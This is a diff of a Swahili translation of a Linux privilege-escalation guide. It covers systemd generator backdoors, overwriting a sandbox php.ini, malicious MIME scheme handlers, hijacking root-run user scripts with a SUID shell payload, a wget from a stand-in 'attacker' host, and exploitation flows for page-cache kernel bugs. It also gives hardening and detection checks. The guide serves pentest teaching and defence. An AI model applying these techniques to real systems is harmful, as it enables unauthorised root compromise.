-Ikiwa huwezi kuwasha upya services mwenyewe lakini unaweza kuhariri unit iliyoanzishwa na socket, huenda ukahitaji tu **kusubiri muunganisho wa client** ili kuchochea utekelezaji wa service iliyoingiziwa backdoor kama root.<sup>[[17]](#references)</sup>
+Ikiwa huwezi kuwasha upya services mwenyewe lakini unaweza kuhariri unit inayoamilishwa na socket, huenda ukahitaji tu **kusubiri muunganisho wa mteja** ili kuanzisha utekelezaji wa service iliyowekewa mlango wa nyuma kama root.<sup>[[17]](#references)</sup>
 
-### systemd generator directories
+### <span class="translation-source-anchor" id="systemd-generator-directories"></span>Saraka za jenereta za systemd
 
-**System generators** ni executables zinazoanzishwa na system manager kabla haijapakia unit files, wakati wa kuwasha mfumo na wa kupakia upya usanidi. Kwa hiyo, ruhusa ya kuandika kwenye system-generator directory (au kwenye generator executable iliyopo) ni njia ya moja kwa moja ya root-code-execution ambayo ni rahisi kukosa ikiwa ukaguzi unatafuta faili za `*.service` na `*.timer` pekee.<sup>[[35]](#references)[[36]](#references)</sup>
+**Jenereta za mfumo** ni programu zinazotekelezeka zinazoanzishwa na meneja wa mfumo kabla ya kupakia faili za unit, wakati wa kuwasha mfumo na pia wakati wa kupakia upya usanidi. Kwa hiyo, ruhusa ya kuandika kwenye saraka ya jenereta za mfumo (au kwenye jenereta inayotekelezeka iliyopo) ni njia ya moja kwa moja ya kutekeleza msimbo kama root ambayo ni rahisi kuikosa ukaguzi unapokagua faili za `*.service` na `*.timer` pekee.<sup>[[35]](#references)[[36]](#references)</sup>
 
-Mpangilio wa kawaida wa utafutaji ni `/run/systemd/system-generators/`, `/etc/systemd/system-generators/`, `/usr/local/lib/systemd/system-generators/`, na `/usr/lib/systemd/system-generators/` (baadhi ya distributions huonyesha `/lib/systemd/system-generators/` kupitia muunganiko wa `/usr`). Executable yenye jina sawa katika directory ya mapema zaidi hufunika ile iliyo kwenye directory ya baadaye. Usichanganye hizi **input executable directories** na `/run/systemd/generator`, `/run/systemd/generator.early`, na `/run/systemd/generator.late`, ambazo zina output ya unit za muda inayozalishwa na generators.<sup>[[35]](#references)</sup>
+Mpangilio wa kawaida wa utafutaji ni `/run/systemd/system-generators/`, `/etc/systemd/system-generators/`, `/usr/local/lib/systemd/system-generators/`, na `/usr/lib/systemd/system-generators/` (baadhi ya usambazaji wa Linux huunganisha `/lib/systemd/system-generators/` kupitia muunganiko wa `/usr`). Programu inayotekelezeka yenye jina sawa katika saraka ya awali hufunika ile iliyo katika saraka inayofuata. Usichanganye **saraka hizi za programu zinazotekelezeka za ingizo** na `/run/systemd/generator`, `/run/systemd/generator.early`, na `/run/systemd/generator.late`, ambazo zina matokeo ya muda ya vitengo yanayotolewa na jenereta.<sup>[[35]](#references)</sup>
 
 Ukaguzi wa haraka:
 
@@ -203,7 +203,7 @@ for d in /run/systemd/system-generators /etc/systemd/system-generators \
 done
 ```
 
-Generator iliyoundwa upya lazima iwe na biti yake ya executable iliyowekwa. Ikiwa primitive ya kuandika inadhibiti baiti lakini si mode, lenga generator ambayo tayari inaweza kutekelezwa; kwa kawaida, kuifuta na kuiandika upya mahali pake huhifadhi metadata yake. Ikiwa directory yenyewe inaweza kuandikwa, unda entry mpya na uweke alama kuwa inaweza kutekelezwa.<sup>[[35]](#references)</sup>
+Jenereta mpya iliyoundwa lazima iwe na biti ya utekelezaji iliyowekwa. Ikiwa njia ya kuandika inadhibiti baiti lakini si modi, lenga jenereta iliyopo ambayo tayari inaweza kutekelezwa; kwa kawaida kuifuta na kuiandika upya mahali pake huhifadhi metadata yake. Ikiwa saraka yenyewe inaweza kuandikwa, unda ingizo jipya na uliweke alama ya kutekelezeka.<sup>[[35]](#references)</sup>
 
 ```bash
 cat > /etc/systemd/system-generators/zz-update <<'EOF'
@@ -216,37 +216,37 @@ EOF
 chmod 755 /etc/systemd/system-generators/zz-update
 ```
 
-Kuanzisha `systemctl daemon-reload` dhidi ya manager ya **system** kunahitaji idhini inayofaa, lakini huendesha upya kila system generator; vinginevyo, subiri reload yenye mamlaka ya juu, operesheni ya kifurushi, au kuwasha upya mfumo. Saraka za user-generator kama `~/.config/systemd/user-generators/` huendeshwa chini ya user manager na **hazitoi root zenyewe**.<sup>[[35]](#references)</sup>
+Kuanzisha `systemctl daemon-reload` kwa meneja wa **mfumo** kunahitaji idhini inayofaa, lakini huendesha tena kila jenereta ya mfumo; vinginevyo, subiri upakiaji upya wenye mamlaka ya juu, operesheni ya kifurushi, au kuwasha upya. Saraka za jenereta za mtumiaji kama vile `~/.config/systemd/user-generators/` huendeshwa chini ya meneja wa mtumiaji na **hazitoi** ufikiaji wa root zenyewe.<sup>[[35]](#references)</sup>
 
-Kwa hardening na hunting, hakiki kila sehemu ya njia na ACL badala ya kuangalia bits za ruhusa za mwisho pekee, weka baseline ya hashes/umiliki wa vifurushi vya generators, na toa arifa kuhusu kuunda, kubadili jina, kubadilisha maudhui, au kubadilisha ruhusa katika saraka zote za ingizo za system-generator. Kufuatilia uandishi ni muhimu kwa sababu generator inayotekelezwa mara moja inaweza kujifuta baada ya kutekelezwa, ilhali mti wa unit uliotengenezwa chini ya `/run/systemd/generator*` hujengwa upya kwenye reload inayofuata.<sup>[[35]](#references)[[36]](#references)</sup>
+Kwa ajili ya kuimarisha usalama na kutafuta vitisho, kagua kila sehemu ya njia na ACL badala ya biti za modi za mwisho pekee, weka kumbukumbu za misingi ya heshi na umiliki wa vifurushi vya jenereta, na toa tahadhari kuhusu mabadiliko ya uundaji, kubadilisha jina, maudhui au ruhusa katika saraka zote za ingizo za jenereta za mfumo. Kufuatilia uandishi ni muhimu kwa sababu jenereta ya mara moja inaweza kujifuta baada ya kutekelezwa, ilhali mti wa vitengo vilivyotengenezwa chini ya `/run/systemd/generator*` hujengwa upya wakati wa upakiaji upya unaofuata.<sup>[[35]](#references)[[36]](#references)</sup>
 
-### Andika juu ya `php.ini` yenye vizuizi inayotumiwa na PHP sandbox yenye mamlaka ya juu
+### <span class="translation-source-anchor" id="overwrite-a-restrictive-phpini-used-by-a-privileged-php-sandbox"></span>Andika juu ya `php.ini` yenye vizuizi inayotumiwa na sandbox ya PHP yenye mamlaka ya juu
 
-Baadhi ya daemon maalum hukagua PHP iliyotolewa na mtumiaji kwa kuendesha `php` yenye **`php.ini` yenye vizuizi** (kwa mfano, `disable_functions=exec,system,...`). Ikiwa msimbo ulio kwenye sandbox bado una **primitive yoyote ya kuandika** (kama `file_put_contents`) na unaweza kufikia **njia halisi ya `php.ini`** inayotumiwa na daemon, unaweza **kuandika juu ya usanidi huo** ili kuondoa vizuizi, kisha utume payload ya pili itakayotekelezwa ikiwa na mamlaka ya juu.<sup>[[2]](#references)</sup>
+Baadhi ya daemoni maalum hukagua PHP iliyotolewa na mtumiaji kwa kuendesha `php` na **`php.ini` yenye vizuizi** (kwa mfano, `disable_functions=exec,system,...`). Ikiwa msimbo ulio kwenye sandbox bado una **njia yoyote ya kuandika** (kama `file_put_contents`) na unaweza kufikia **njia kamili ya `php.ini`** inayotumiwa na daemon, unaweza **kuandika juu ya usanidi huo** ili kuondoa vizuizi, kisha kuwasilisha shehena ya pili inayotekelezwa kwa mamlaka ya juu.<sup>[[2]](#references)</sup>
 
 Mtiririko wa kawaida:
 
-1. Payload ya kwanza huandika juu ya usanidi wa sandbox.
-2. Payload ya pili hutekeleza msimbo baada ya functions hatari kuwashwa tena.
+1. Shehena ya kwanza huandika juu ya usanidi wa sandbox.
+2. Shehena ya pili hutekeleza msimbo kwa kuwa vitendaji hatari vimewezeshwa tena.
 
-Mfano mdogo (badilisha njia itumiwayo na daemon):
+Mfano wa chini kabisa (badilisha njia inayotumiwa na daemon):
 
 ```php
 <?php
 file_put_contents('/path/to/sandbox/php.ini', "disable_functions=\n");
 ```
 
-Ikiwa daemon inaendeshwa kama root (au inathibitisha kwa kutumia paths zinazomilikiwa na root), utekelezaji wa pili hupata muktadha wa root. Hii kimsingi ni **privilege escalation kupitia config overwrite** wakati runtime iliyo kwenye sandbox bado inaweza kuandika faili.
+Ikiwa daemon inaendeshwa kama root (au hukagua kwa kutumia njia zinazomilikiwa na root), utekelezaji wa pili hutoa muktadha wa root. Huu kimsingi ni **kupandisha mamlaka kwa kuandika juu ya usanidi** wakati mazingira ya utekelezaji yaliyo kwenye sandbox bado yanaweza kuandika faili.
 
 ### binfmt_misc
 
-`binfmt_misc` huweka registrations chini ya `/proc/sys/fs/binfmt_misc`; kila registration huhusisha pattern ya aina ya faili na interpreter. Athari kwa privileges hutegemea nani anaweza kubadilisha registration na ni process gani baadaye hutekeleza faili linalolingana, kwa hivyo thibitisha masharti hayo kabla ya kuchukulia hili kama njia ya privilege escalation.<sup>[[21]](#references)</sup>
+`binfmt_misc` huweka usajili wazi katika `/proc/sys/fs/binfmt_misc`; kila usajili huhusisha muundo wa aina ya faili na kitafsiri. Athari kwa mamlaka hutegemea ni nani anayeweza kubadilisha usajili na ni mchakato gani baadaye hutekeleza faili inayolingana, kwa hiyo hakikisha masharti hayo kabla ya kuchukulia hili kama njia ya kupandisha mamlaka.<sup>[[21]](#references)</sup>
 
-Helper inayotekelezeka yenye `CAP_DAC_OVERRIDE` inaweza kuwa njia tofauti ya registration ikiwa inakubali data inayodhibitiwa na mpigaji na kuiandika kwenye `/proc/sys/fs/binfmt_misc/register`, hata wakati mpigaji hawezi kuandika kwenye node hiyo moja kwa moja. Kagua ingizo na tabia ya uandishi ya helper bila kuiendesha wakati wa enumeration. Ikiwa rule iliyosajiliwa inatumia flag ya `C`, interpreter hupokea credentials kulingana na binary inayolingana; kwa hiyo, SUID match inayomilikiwa na root inaweza kuendesha interpreter inayodhibitiwa na mpigaji kama root. Thibitisha mount na sera ya registration ya `binfmt_misc`, uwezo halisi wa helper, rule na njia kamili ya interpreter, target ya SUID inayotekelezeka, na kama `no_new_privs` au mount ya `nosuid` inazuia mabadiliko ya SUID. Capability bit au maandishi ya path yaliyopachikwa pekee ni kidokezo cha kuchunguza tu.<sup>[[21]](#references)</sup> Angalia [execve(2)](https://man7.org/linux/man-pages/man2/execve.2.html) kwa masharti yanayozuia SUID.
+Programu saidizi inayotekelezeka yenye `CAP_DAC_OVERRIDE` inaweza kuwa njia tofauti ya usajili ikiwa inakubali data inayodhibitiwa na mwitoaji na kuiandika kwenye `/proc/sys/fs/binfmt_misc/register`, hata wakati mwitoaji hawezi kuandika kwenye kifundo hicho moja kwa moja. Kagua ingizo na tabia ya uandishi ya programu saidizi bila kuitekeleza wakati wa kuorodhesha. Ikiwa kanuni iliyosajiliwa inatumia alama `C`, kitafsiri hupokea vitambulisho vya ufikiaji kulingana na faili inayolingana; kwa hivyo faili inayolingana inayomilikiwa na root na yenye SUID inaweza kuendesha kitafsiri kinachodhibitiwa na mwitoaji kama root. Thibitisha uwekaji wa `binfmt_misc` na sera ya usajili, uwezo halisi wa programu saidizi, kanuni kamili na njia ya kitafsiri, lengo la SUID linalotekelezeka, na kama `no_new_privs` au uwekaji wa `nosuid` hukandamiza mabadiliko ya SUID. Biti ya uwezo au mfuatano wa njia uliopachikwa pekee ni kidokezo cha uchunguzi tu.<sup>[[21]](#references)</sup> Tazama [execve(2)](https://man7.org/linux/man-pages/man2/execve.2.html) kwa masharti ya kuzimwa kwa SUID.
 
-### Kubadilisha handlers za schema (kama http: au https:)
+### <span class="translation-source-anchor" id="overwrite-schema-handlers-like-http-or-https"></span>Kubatilisha vidhibiti vya schema (kama vile http: au https:)
 
-Mazingira ya desktop hutumia MIME associations na desktop entries kuchagua programu ya kutumia kwa URI schemes; mshambuliaji anayeweza kuandika kwenye usanidi husika wa mtumiaji na directories za desktop-entry anaweza kuelekeza schemes hizo kwenye launcher anayoidhibiti. Kwa kurekebisha faili la `$HOME/.config/mimeapps.list` ili lielekeze handlers za URL za HTTP na HTTPS kwenye faili hasidi (kwa mfano, `x-scheme-handler/http=evil.desktop` na `x-scheme-handler/https=evil.desktop`), kubofya kwa mtumiaji kunaweza kuendesha desktop entry hiyo.<sup>[[22]](#references)[[23]](#references)[[24]](#references)</sup>
+Mazingira ya eneo-kazi hutumia uhusishaji wa MIME na maingizo ya eneo-kazi kuchagua programu ya kushughulikia mipango ya URI; mshambulizi anayeweza kuandika katika usanidi husika wa mtumiaji na saraka za maingizo ya eneo-kazi anaweza kuelekeza mipango hiyo kwa kizindua anachodhibiti. Kwa kurekebisha faili ya `$HOME/.config/mimeapps.list` ili kuelekeza vidhibiti vya URL za HTTP na HTTPS kwenye faili hasidi (kwa mfano, `x-scheme-handler/http=evil.desktop` na `x-scheme-handler/https=evil.desktop`), kubofya kwa mtumiaji kunaweza kuendesha ingizo hilo la eneo-kazi.<sup>[[22]](#references)[[23]](#references)[[24]](#references)</sup>
 
 ```bash
 [Desktop Entry]
@@ -256,11 +256,11 @@ Exec=/bin/sh -c "id > /tmp/mime-handler-pwned"
 MimeType=x-scheme-handler/http;x-scheme-handler/https;
 ```
 
-### Root kuendesha scripts/binaries zinazoweza kuandikwa na mtumiaji
+### <span class="translation-source-anchor" id="root-executing-user-writable-scriptsbinaries"></span>Root kuendesha hati/jozi zinazoweza kuandikwa na mtumiaji
 
-Ikiwa mtiririko wa kazi wenye ruhusa za juu unaendesha kitu kama `/bin/sh /home/username/.../script` (au binary yoyote ndani ya saraka inayomilikiwa na mtumiaji asiye na ruhusa za juu), unaweza kuuteka:<sup>[[1]](#references)</sup>
+Ikiwa utaratibu wenye mapendeleo ya juu unaendesha kitu kama `/bin/sh /home/username/.../script` (au jozi yoyote iliyo ndani ya saraka inayomilikiwa na mtumiaji asiye na mapendeleo), unaweza kukiteka:<sup>[[1]](#references)</sup>
 
-- **Tambua utekelezaji:** fuatilia michakato kwa kutumia pspy ili kunasa root ikiendesha njia zinazodhibitiwa na mtumiaji.<sup>[[25]](#references)</sup>
+- **Tambua uendeshaji:** fuatilia michakato kwa pspy ili kunasa root ikiendesha njia zinazodhibitiwa na mtumiaji.<sup>[[25]](#references)</sup>
 
 ```bash
 wget http://attacker/pspy64 -O /dev/shm/pspy64
@@ -268,8 +268,8 @@ chmod +x /dev/shm/pspy64
 /dev/shm/pspy64   # wait for root commands pointing to your writable path
 ```
 
-- **Thibitisha uwezo wa kuandika:** hakikisha faili lengwa na saraka yake vinamilikiwa na mtumiaji wako na unaweza kuviandikia.
-- **Hijack faili lengwa:** hifadhi nakala ya binary/script asilia na uweke payload inayounda SUID shell (au kutekeleza kitendo kingine chochote cha root), kisha rejesha ruhusa:
+- **Thibitisha uwezo wa kuandika:** hakikisha faili lengwa na saraka yake vyote vinamilikiwa/ vinaweza kuandikwa na mtumiaji wako.
+- **Tekeleza utekaji wa lengo:** hifadhi nakala ya jozi/hati asili na uweke shehena inayounda ganda la SUID (au kutekeleza kitendo kingine chochote cha root), kisha urejeshe ruhusa:
 
 ```bash
 mv server-command server-command.bk
@@ -282,80 +282,80 @@ EOF
 chmod +x server-command
 ```
 
-- **Anzisha kitendo chenye upendeleo** (kwa mfano, kubonyeza kitufe cha UI kinachoanzisha helper). Root itakapoendesha tena njia iliyotekwa, pata shell yenye upendeleo uliopandishwa kwa `./rootshell -p`.
+- **Anzisha kitendo chenye mapendeleo ya juu** (kwa mfano, kubonyeza kitufe cha UI kinachoanzisha programu saidizi). Root itakapotekeleza tena njia iliyotekwa, pata ganda lililopandishwa mapendeleo kwa kutumia `./rootshell -p`.
 
-### Marekebisho ya faili ya binary yenye upendeleo yanayohusu page cache pekee
+### <span class="translation-source-anchor" id="page-cache-only-file-modification-of-privileged-binaries"></span>Urekebishaji wa jozi zenye mapendeleo ya juu unaoathiri akiba ya ukurasa pekee
 
-Baadhi ya hitilafu za kernel hazibadilishi faili **kwenye diski**. Badala yake, hukuruhusu kurekebisha **nakala ya page cache** pekee ya faili inayosomeka. Ukiweza kulenga binary ya **setuid** au inayoendeshwa na **root** kwa njia nyingine, utekelezaji unaofuata unaweza kuendesha byte zinazodhibitiwa na mshambuliaji kutoka kwenye kumbukumbu na kupandisha upendeleo, hata kama hash ya faili kwenye diski haijabadilika.<sup>[[3]](#references)[[4]](#references)</sup>
+Baadhi ya hitilafu za kernel hazirekebishi faili **kwenye diski**. Badala yake, hukuruhusu kurekebisha **nakala iliyo kwenye akiba ya ukurasa** pekee ya faili inayoweza kusomwa. Ikiwa unaweza kulenga jozi ya **setuid** au inayotekelezwa na **root** kwa njia nyingine, uendeshaji unaofuata unaweza kutumia baiti zinazodhibitiwa na mshambulizi kutoka kwenye kumbukumbu na kupandisha mapendeleo, ingawa heshi ya faili iliyo kwenye diski haijabadilika.<sup>[[3]](#references)[[4]](#references)</sup>
 
-Hili linafaa kueleweka kama **primitive ya kuandika faili wakati wa runtime pekee**:<sup>[[3]](#references)</sup>
+Ni muhimu kufikiria hili kama **uwezo wa kuandika faili wakati wa uendeshaji pekee**:<sup>[[3]](#references)</sup>
 
-- **Diski hubaki safi**: inode na byte zilizo kwenye diski hazibadiliki
-- **Kumbukumbu hubadilika**: michakato inayosoma au kutekeleza ukurasa uliohifadhiwa kwenye cache hupata maudhui yaliyorekebishwa na mshambuliaji
-- **Athari ni ya muda**: mabadiliko hupotea baada ya kuwasha upya au ukurasa kuondolewa kwenye cache
+- **Diski hubaki safi**: inode na baiti zilizo kwenye diski hazibadiliki
+- **Kumbukumbu imechafuliwa**: michakato inayosoma/kuendesha ukurasa uliohifadhiwa kwenye akiba hupata maudhui yaliyorekebishwa na mshambulizi
+- **Athari ni ya muda**: mabadiliko hutoweka baada ya kuwasha upya au kufukuzwa kwenye akiba
 
-Primitive hii iko kati ya **uandishi wa faili kiholela** wa kawaida na hitilafu za zamani za **matumizi mabaya ya page cache** kama Dirty COW / Dirty Pipe:<sup>[[3]](#references)</sup>
+Uwezo huu uko kati ya **uwezo wa kuandika faili kiholela** wa kawaida na hitilafu za zamani za **matumizi mabaya ya akiba ya ukurasa** kama Dirty COW / Dirty Pipe:<sup>[[3]](#references)</sup>
 
-- Dirty COW ilitegemea race condition
-- Dirty Pipe ilikuwa na vizuizi vya nafasi ya uandishi
-- Primitive ya page-cache-only inaweza kuwa ya kutegemewa zaidi ikiwa njia yenye hitilafu inaruhusu uandishi wa moja kwa moja kwenye kurasa za faili zilizo kwenye cache
+- Dirty COW ilitegemea mashindano ya wakati
+- Dirty Pipe ilikuwa na vizuizi vya nafasi ya kuandika
+- Uwezo unaoathiri akiba ya ukurasa pekee unaweza kuwa wa kutegemewa zaidi ikiwa njia yenye hitilafu inaruhusu uandishi wa moja kwa moja kwenye kurasa zilizo kwenye akiba na zinazoungwa mkono na faili
 
-#### Mtiririko wa jumla wa privesc
+#### <span class="translation-source-anchor" id="generic-privesc-flow"></span>Mtiririko wa jumla wa kupandisha mapendeleo
 
-1. Pata primitive ya kernel inayoweza kuandika kwenye **kurasa za page cache zinazoungwa mkono na faili**
-2. Itumie dhidi ya **binary yenye upendeleo inayosomeka** au faili nyingine inayoendeshwa na root
-3. Anzisha utekelezaji **kabla** ukurasa haujaondolewa kwenye cache
-4. Pata utekelezaji wa code kama root huku faili iliyo kwenye diski bado ikionekana kuwa haijabadilishwa
+1. Pata uwezo wa kernel unaoweza kuandika kwenye **kurasa za akiba ya ukurasa zinazoungwa mkono na faili**
+2. Itumie dhidi ya **binary yenye ruhusa za juu inayosomeka** au faili nyingine inayotekelezwa na root
+3. Anzisha utekelezaji **kabla** ukurasa haujaondolewa kwenye akiba
+4. Pata uwezo wa kutekeleza msimbo kama root huku faili iliyo kwenye diski bado ikionekana haijabadilishwa
 
-Malengo yenye thamani kubwa kwa kawaida ni:
+Malengo ya kawaida yenye thamani kubwa:
 
 - Binary za **setuid-root**
-- Helpers zinazoanzishwa na **huduma za root**
-- Binary zinazoendeshwa mara nyingi kutoka kwenye **containers zinazoshiriki kernel/page cache ya host**
+- Programu saidizi zinazoanzishwa na **huduma za root**
+- Binary zinazotekelezwa mara kwa mara kutoka kwenye **kontena zinazoshiriki kernel/akiba ya kurasa za seva pangishi**
 
-#### Mfano wa njia ya AF_ALG + `splice()`
+#### <span class="translation-source-anchor" id="af_alg--splice-example-path"></span>Mfano wa njia ya AF_ALG + `splice()`
 
-Copy Fail (CVE-2026-31431) ni mfano mzuri wa kundi hili. Njia yenye hitilafu ilikuwa kwenye API ya Linux ya crypto userspace (`AF_ALG` / `algif_aead`):<sup>[[3]](#references)[[4]](#references)[[5]](#references)[[6]](#references)[[7]](#references)</sup>
+Copy Fail (CVE-2026-31431) ni mfano mzuri wa aina hii. Njia iliyo hatarini ilikuwa katika API ya watumiaji ya kriptografia ya Linux (`AF_ALG` / `algif_aead`):<sup>[[3]](#references)[[4]](#references)[[5]](#references)[[6]](#references)[[7]](#references)</sup>
 
-- `splice()` inaweza kuhamisha marejeleo ya kurasa za page cache kutoka kwenye faili inayosomeka hadi kwenye scatterlist ya crypto TX
-- njia ya `algif_aead` ya kusimbua data mahali pale ilipotoka ilitumia tena buffer za chanzo na lengwa
-- `authencesn` kisha ikaandika kwenye eneo la tag la lengwa
-- eneo hilo lilipokuwa bado likirejelea kurasa za faili zilizowekwa kwa `splice()`, uandishi uliingia kwenye **page cache ya faili lengwa**
+- `splice()` inaweza kuhamisha marejeleo ya kurasa za akiba ya kurasa kutoka faili inayosomeka hadi kwenye orodha ya scatter ya TX ya kriptografia
+- Njia ya usimbuaji fiche ya `algif_aead` inayotumia bafa zilezile kwa chanzo na lengwa ilitumia tena bafa za chanzo na lengwa
+- Kisha `authencesn` iliandika kwenye eneo la lebo ya lengwa
+- Eneo hilo lilipokuwa bado linarejelea kurasa za faili zilizopitishwa kwa splice, uandishi uliishia kwenye **akiba ya kurasa ya faili lengwa**
 
-Kwa hiyo, mbinu ya kuvutia si CVE yenyewe, bali muundo huu:
+Kwa hiyo mbinu ya kuvutia si CVE yenyewe, bali muundo huu:
 
-- **pitisha kurasa za cache zinazoungwa mkono na faili kwenye mfumo mdogo wa kernel**
-- fanya mfumo huo **uzichukulie kama matokeo yanayoweza kuandikwa**
-- anzisha ubadilishaji mdogo unaodhibitiwa kwenye kumbukumbu
+- **pitisha kurasa za akiba zenye faili kama chanzo kwenye mfumo mdogo wa kernel**
+- fanya mfumo mdogo **uzichukulie kama matokeo yanayoweza kuandikwa**
+- anzisha uandikaji-upya mdogo unaodhibitiwa kwenye kumbukumbu
 
-PoC ya umma ilitumia **uandishi wa byte 4** unaorudiwa ili kubandika `/usr/bin/su` kwenye kumbukumbu, kisha ikaitekeleza.<sup>[[4]](#references)[[7]](#references)</sup>
+PoC ya umma ilitumia **uandishi wa baiti 4 unaorudiwa** kurekebisha `/usr/bin/su` kwenye kumbukumbu na kisha kuitekeleza.<sup>[[4]](#references)[[7]](#references)</sup>
 
-#### Mfano wa njia ya kloni ya ESP / XFRM + netfilter TEE
+#### <span class="translation-source-anchor" id="esp--xfrm--netfilter-tee-clone-example-path"></span>Mfano wa njia ya ESP / XFRM + nakala ya netfilter TEE
 
-DirtyClone (CVE-2026-43503) inaonyesha aina nyingine ya muundo huohuo wa **uandishi-wa-root unaohusu page-cache-only**, lakini safari hii sehemu inayopokea data ni **usimbuaji wa IPsec ESP** badala ya `AF_ALG`.<sup>[[8]](#references)[[9]](#references)[[10]](#references)[[11]](#references)</sup>
+DirtyClone (CVE-2026-43503) inaonyesha tofauti nyingine ya muundo uleule wa **kuandika kwenye root kupitia akiba ya kurasa pekee** , lakini safari hii mahali pa kuandika ni **usimbuaji fiche wa IPsec ESP** badala ya `AF_ALG`.<sup>[[8]](#references)[[9]](#references)[[10]](#references)[[11]](#references)</sup>
 
-Mbinu muhimu ni hatua ya **kuficha asili ya metadata**:
+Mbinu muhimu ni **hatua ya kuficha asili ya metadata**:
 
-- `splice()` huweka **ukurasa wa page cache unaoungwa mkono na faili na ulio wa kusoma-tu** ndani ya pakiti ya ESP-in-UDP
-- kinga ya awali ya DirtyFrag iliweka alama `SKBFL_SHARED_FRAG` kwenye skb hiyo ili `esp_input()` **inukuu data kabla ya kuisimbua**
-- netfilter `TEE` hurudia pakiti kupitia `nf_dup_ipv4()` -> `__pskb_copy_fclone()`
-- kloni huhifadhi **rejeleo lilelile la kimwili la page cache** lakini hupoteza `SKBFL_SHARED_FRAG`
-- kisha `esp_input()` huchukulia kloni kuwa salama na kuendesha usimbuaji wa **`cbc(aes)` mahali pale pale** kwenye ukurasa unaoungwa mkono na faili
+- `splice()` huweka **ukurasa wa akiba ya kurasa wa faili usioruhusu kuandikwa** ndani ya pakiti ya ESP-in-UDP
+- Upunguzaji wa awali wa DirtyFrag uliweka lebo `SKBFL_SHARED_FRAG` kwenye skb hiyo ili `esp_input()` **inakili kabla ya kusimbua**
+- netfilter `TEE` hunakili pakiti kupitia `nf_dup_ipv4()` -> `__pskb_copy_fclone()`
+- nakala hubakiza **rejeleo lilelile la ukurasa halisi kwenye akiba ya kurasa** lakini hupoteza `SKBFL_SHARED_FRAG`
+- `esp_input()` kisha huchukulia nakala hiyo kuwa salama na kutekeleza **usimbuaji fiche wa `cbc(aes)` moja kwa moja ndani ya eneo lilelile** kwenye ukurasa unaoungwa mkono na faili
 
-Kwa hiyo, funzo kwa wakaguzi ni pana zaidi ya CVE hii: ikiwa kinga inategemea **metadata ya skb/ukurasa** kuamua kama operesheni lazima inakili data kwanza, njia yoyote ya **kloni/nakala inayohifadhi ukurasa wa msingi lakini kuondoa metadata** inaweza kufungua tena primitive ya uandishi bila kuonekana.
+Kwa hiyo, funzo kwa wakaguzi ni pana zaidi ya CVE hii: ikiwa hatua ya kupunguza athari hutegemea **metadata ya skb/ukurasa** kuamua iwapo operesheni lazima ianze kwa kunakili, njia yoyote ya **kunakili/kutengeneza nakala inayohifadhi ukurasa msingi lakini kuondoa metadata** inaweza kufungua tena kimyakimya uwezo wa kuandika.
 
-Mtiririko wa kawaida wa unyonyaji:
+Mtiririko wa kawaida wa unyonyaji wa udhaifu:
 
-1. `unshare(CLONE_NEWUSER | CLONE_NEWNET)` ili kupata **`CAP_NET_ADMIN` ndani ya network namespace ya faragha**
-2. washa loopback na usakinishe sheria ya **netfilter `TEE`** katika `mangle/OUTPUT`
-3. sakinisha XFRM ESP transport SA kupitia `NETLINK_XFRM`
-4. weka kila neno lengwa la byte 4 kwenye sehemu ya SA `seq_hi` (ujanja wa kuchagua neno wa DirtyFrag)
-5. tuma pakiti ya ESP-in-UDP iliyopitishwa kwa `splice()` ili **kloni ya TEE** ifike kwenye `esp_input()` na isimbuliwe **mahali pale pale**
-6. rudia hadi nakala ya page cache ya `/usr/bin/su` au executable nyingine yenye upendeleo iwe na code inayodhibitiwa na mshambuliaji
+1. `unshare(CLONE_NEWUSER | CLONE_NEWNET)` ili kupata **`CAP_NET_ADMIN` ndani ya nafasi binafsi ya majina ya mtandao**
+2. washa loopback na usakinishe **kanuni ya netfilter `TEE`** kwenye `mangle/OUTPUT`
+3. sakinisha **SA za usafirishaji za XFRM ESP** kupitia `NETLINK_XFRM`
+4. simba kila neno lengwa la baiti 4 katika sehemu ya `seq_hi` ya SA (mbinu ya DirtyFrag ya kuchagua neno)
+5. tuma pakiti ya ESP-in-UDP iliyounganishwa ili **nakala ya TEE** ifike kwenye `esp_input()` na isimbue **moja kwa moja ndani ya eneo lilelile**
+6. rudia hadi nakala ya akiba ya kurasa ya `/usr/bin/su` au programu nyingine inayohitaji ruhusa za juu iwe na msimbo unaodhibitiwa na mshambuliaji
 
-Kwa upande wa utendaji, athari ni sawa na mfano wa `AF_ALG`: faili kwenye diski hubaki safi, lakini `execve()` hutumia **byte zilizobadilishwa kwenye page cache** na kutoa root.<sup>[[8]](#references)[[9]](#references)</sup>
+Kwa upande wa utendaji, athari ni sawa na mfano wa `AF_ALG`: faili iliyo kwenye diski hubaki safi, lakini `execve()` hutumia **baiti zilizobadilishwa kwenye akiba ya kurasa** na kupata ufikiaji wa root.<sup>[[8]](#references)[[9]](#references)</sup>
 
-Ukaguzi muhimu wa kubaini uwezekano wa kuathiriwa na aina hii:
+Ukaguzi muhimu wa kubaini uwezekano wa kuathiriwa na lahaja hii:
 
 ```bash
 unshare -Urn true 2>/dev/null && echo "user+net namespaces available"
@@ -366,9 +366,9 @@ modprobe -n -v esp6 2>/dev/null
 lsmod | egrep 'xt_TEE|nf_dup_ipv4|esp4|esp6|x_tables'
 ```
 
-Kupunguza attack surface kwa muda mfupi pia hutegemea njia mahususi hapa: kusasisha hadi kernel yenye `48f6a5356a33` hurekebisha njia ya clone, huku kuzuia upakiaji wa `xt_TEE` kiotomatiki kukiondoa **hatua ya flag-laundering**, na kuzuia `esp4` / `esp6` kukiondoa **decrypt sink**.<sup>[[8]](#references)[[9]](#references)[[10]](#references)[[11]](#references)</sup>
+Kupunguza uso wa mashambulizi kwa muda mfupi pia kunategemea njia mahususi hapa: kuboresha hadi kernel iliyo na `48f6a5356a33` hurekebisha njia ya nakala, ilhali kuzuia upakiaji otomatiki wa `xt_TEE` huondoa **hatua ya kuficha bendera** , na kuzuia `esp4` / `esp6` huondoa **sehemu ya usimbuaji fiche**.<sup>[[8]](#references)[[9]](#references)[[10]](#references)[[11]](#references)</sup>
 
-#### Uwezekano wa kuathirika na utafutaji
+#### <span class="translation-source-anchor" id="exposure-and-hunting"></span>Kubaini uwezekano wa kuathiriwa na kutafuta dalili
 
 Ikiwa unashuku aina hii ya hitilafu, usitegemee ukaguzi wa uadilifu wa diski pekee. Pia hakikisha:
 
@@ -379,28 +379,28 @@ lsmod | grep algif_aead
 find / -perm -4000 -type f 2>/dev/null
 ```
 
-Thamani za usanidi zilizo hapa chini hutofautisha kiolesura kinachoweza kupakiwa na kilichojengwa ndani ya kernel; sheria za ujenzi wa crypto hupanga `CONFIG_CRYPTO_USER_API_AEAD` kuwa `algif_aead`.<sup>[[26]](#references)[[27]](#references)</sup>
